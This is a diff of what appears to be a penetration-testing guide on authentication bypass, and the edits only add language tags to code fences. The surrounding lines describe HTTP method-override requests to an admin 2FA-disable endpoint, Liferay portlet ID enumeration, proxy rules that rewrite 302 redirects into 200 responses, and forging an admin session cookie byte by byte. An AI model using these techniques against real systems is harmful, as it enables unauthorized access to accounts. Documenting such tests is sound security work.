@@ -95,7 +95,7 @@ Host: target.example.com
 X-HTTP-Method-Override: GET
 ```
 
-```
+```http
 GET /admin/disable-2fa?_method=POST HTTP/1.1
 ```
 
@@ -113,7 +113,7 @@ GET /admin/disable-2fa?_method=POST HTTP/1.1
 Liferay CMS exposes portlets via `p_p_id` URL parameter. Numeric portlet IDs can
 be iterated to access portlets not linked from login page.
 
-```
+```text
 https://target.example.com/web/guest/home?p_p_id=58
 ```
 
@@ -189,7 +189,7 @@ gate.
 
 **Caido Match & Replace Rules:**
 
-```
+```text
 Match type: Response header
 Match: HTTP/1.1 302 Found
 Replace: HTTP/1.1 200 OK
@@ -367,14 +367,14 @@ creating multiple test accounts and comparing cookie bytes.
 
 **Step 1: Compare cookies across accounts:**
 
-```
+```text
 Account "test1":  010243E8A7DE54B7D908...0005 7400 6500 7300 7400 3100 00012F00FF
 Account "test2":  010284E4333B55B7D908...0005 7400 6500 7300 7400 3200 00012F00FF
 ```
 
 **Step 2: Map character encoding (UTF-16LE):**
 
-```
+```text
 a = 6100,  d = 6400,  i = 6900,  m = 6D00,  n = 6E00
 t = 7400,  e = 6500,  s = 7300,  1 = 3100,  2 = 3200
 ```
@@ -384,7 +384,7 @@ username][4-byte suffix]`
 
 **Step 3: Construct Admin Cookie:**
 
-```
+```text
 "admin" = 6100 6400 6D00 6900 6E00  (5 chars, length byte = 05)
 
 Crafted cookie:
@@ -393,7 +393,7 @@ Crafted cookie:
 
 **Step 4: Test Prefix Byte Variations:**
 
-```
+```text
 # If 0102 returns error, try 0100:
 0100 [session bytes] 0005 6100 6400 6D00 6900 6E00 00012F00FF
 # 0102 vs 0100 may indicate role/privilege flag byte
